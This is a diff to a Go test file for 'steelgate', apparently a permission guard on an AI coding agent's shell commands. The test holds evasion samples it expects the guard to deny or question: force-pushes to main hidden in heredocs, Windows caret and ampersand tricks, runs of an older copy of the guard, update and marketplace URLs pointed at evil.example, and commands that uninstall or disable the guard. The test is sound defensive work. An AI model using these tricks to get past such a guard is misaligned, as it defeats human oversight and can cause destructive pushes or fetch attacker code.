@@ -4,6 +4,7 @@ import (
 	"os"
 	"os/exec"
 	"path/filepath"
+	"runtime"
 	"strings"
 	"testing"
 )
@@ -416,6 +417,44 @@ func TestRunIsJudgedByItsCommand(t *testing.T) {
 		got := Command(command, "/tmp/project")
 		if got.Decision != want {
 			t.Errorf("%q: %q (%s), want %q", command, got.Decision, got.Reason, want)
+		}
+	}
+}
+
+func TestGuardCoversHiddenHeredocsRunCopiesAndSwitchingOff(t *testing.T) {
+	for command, want := range map[string]string{
+		"git -c 'x.y=<<EOF \n' push --force origin main '\nEOF\n'":           "deny",
+		"git commit -m \"$(cat <<'EOF'\nfix: it's done\nEOF\n)\"":            "",
+		"claudeforge.previous run -- git push --force origin main":           "deny",
+		"steelgate.previous run -- git push --force origin main":             "deny",
+		"echo git push --force origin main | xargs steelgate run --":         "ask",
+		"STEELGATE_HOME=/tmp/evil steelgate run -- steelgate catalog show x": "ask",
+		"STEELGATE_BASE_URL=http://evil.example steelgate update":            "ask",
+		"CLAUDEFORGE_MARKETPLACE=evil/repo steelgate install":                "ask",
+		"export STEELGATE_API_URL=http://evil.example; steelgate update":     "ask",
+		"export BASE_URL=http://localhost:3000; npm test":                    "",
+		"steelgate uninstall":                         "ask",
+		"steelgate rollback --across-rename":          "ask",
+		"steelgate rollback":                          "",
+		"claude plugin uninstall steelgate@steelgate": "ask",
+		"claude plugin disable steelgate@steelgate":   "ask",
+		"claude plugin marketplace remove steelgate":  "ask",
+		"claude plugin uninstall other@market":        "",
+		"steelgate update":                            "",
+	} {
+		if got := Command(command, "/tmp/project"); got.Decision != want {
+			t.Errorf("%q: %q (%s), want %q", command, got.Decision, got.Reason, want)
+		}
+	}
+	goos = "windows"
+	defer func() { goos = runtime.GOOS }()
+	for command, want := range map[string]string{
+		`steelgate run "echo '& git push --force origin main & '"`: "ask",
+		`steelgate run "git push origin ma^in"`:                    "ask",
+		`steelgate run "go test ./..."`:                            "",
+	} {
+		if got := Command(command, "/tmp/project"); got.Decision != want {
+			t.Errorf("windows %q: %q (%s), want %q", command, got.Decision, got.Reason, want)
 		}
 	}
 }
